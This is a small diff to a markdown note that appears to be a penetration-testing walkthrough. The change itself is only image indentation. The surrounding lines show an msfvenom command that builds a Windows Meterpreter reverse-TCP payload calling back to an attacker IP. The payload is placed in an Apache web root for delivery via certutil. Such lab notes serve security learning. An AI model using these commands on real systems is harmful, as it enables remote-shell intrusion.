@@ -330,7 +330,7 @@ We use the **Metasploit** tool to generate a payload, and the `certutil` process
 ```
 msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.152.139 LPORT=443 -f exe > /var/www/html/bad.exe
 ```
-![750](Pasted%20image%2020261208234249.png)
+   ![750](Pasted%20image%2020261208234249.png)
 
 - Point : Its important you start your **Apache** web-service before set your payload on HTML publish path.
 
